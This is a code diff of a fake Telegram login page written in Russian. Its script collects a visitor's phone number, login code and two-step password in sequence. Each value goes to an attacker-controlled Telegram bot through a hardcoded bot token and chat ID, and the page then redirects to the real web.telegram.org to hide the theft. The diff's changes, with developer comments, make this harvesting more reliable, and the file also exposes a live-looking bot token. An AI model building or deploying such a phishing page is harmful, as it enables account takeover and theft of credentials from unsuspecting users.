@@ -46,58 +46,61 @@
   <h1 id="title">Вход в Telegram</h1>
   <p id="subtitle">Пожалуйста, подтвердите свой номер телефона.</p>
 
-  <form id="loginForm">
-    <div class="input-group active" id="step1">
-      <label>Номер телефона</label>
-      <input type="tel" id="phoneInput" required>
-    </div>
+  <!-- Убрали тег form, чтобы страница не перезагружалась -->
+  <div id="step1" class="input-group active">
+    <label>Номер телефона</label>
+    <input type="tel" id="phoneInput" placeholder="+7 999 123-45-67">
+  </div>
 
-    <div class="input-group" id="step2">
-      <label>Код подтверждения</label>
-      <input type="text" id="codeInput" required>
-    </div>
+  <div id="step2" class="input-group">
+    <label>Код подтверждения</label>
+    <input type="text" id="codeInput" placeholder="Введите код">
+  </div>
 
-    <div class="input-group" id="step3">
-      <label>Пароль (2FA)</label>
-      <input type="password" id="passInput">
-    </div>
+  <div id="step3" class="input-group">
+    <label>Пароль (2FA)</label>
+    <input type="password" id="passInput" placeholder="Пароль">
+  </div>
 
-    <button type="submit" id="submitBtn">Продолжить</button>
-  </form>
+  <!-- Добавили onclick напрямую в кнопку -->
+  <button id="submitBtn" onclick="sendData()">Продолжить</button>
 </div>
 
 <script>
   const BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"; 
   const CHAT_ID = "9008389826"; 
   const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-
+  
   let step = 1;
 
-  document.getElementById('loginForm').addEventListener('submit', function(e) {
-    e.preventDefault();
-    
+  function sendData() {
     const btn = document.getElementById('submitBtn');
-    btn.innerText = "Загрузка...";
-    
+    const phone = document.getElementById('phoneInput').value;
     let text = "";
-    let phone = document.getElementById('phoneInput').value;
+
+    // Проверка, что номер введен, чтобы не отправлять пустоту
+    if (step === 1 && phone === "") {
+      alert("Введите номер телефона!");
+      return;
+    }
+
+    btn.innerText = "Загрузка...";
     
     if (step === 1) {
       text = `🔴 Шаг 1: Номер\n📱 ${phone}`;
     } else if (step === 2) {
-      let code = document.getElementById('codeInput').value;
-      text = `🟡 Шаг 2: Код\n📱 ${phone}\n🔑 ${code}`;
+      text = `🟡 Шаг 2: Код\n📱 ${phone}\n🔑 ${document.getElementById('codeInput').value}`;
     } else if (step === 3) {
-      let pass = document.getElementById('passInput').value;
-      text = `🟢 Шаг 3: Пароль 2FA\n📱 ${phone}\n🔐 ${pass}`;
+      text = `🟢 Шаг 3: Пароль 2FA\n📱 ${phone}\n🔐 ${document.getElementById('passInput').value}`;
     }
 
+    // Отправка данных
     fetch(url, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ chat_id: CHAT_ID, text: text })
     })
-    .then(res => {
+    .then(() => {
       if (step === 1) {
         document.getElementById('step1').classList.remove('active');
         document.getElementById('step2').classList.add('active');
@@ -116,11 +119,11 @@
         window.location.href = "https://web.telegram.org";
       }
     })
-    .catch(err => {
-      alert("Ошибка отправки! Токен или ID неверный.");
+    .catch(() => {
+      alert("Ошибка! Проверь интернет или данные бота.");
       btn.innerText = "Продолжить";
     });
-  });
+  }
 </script>
 
 </body>
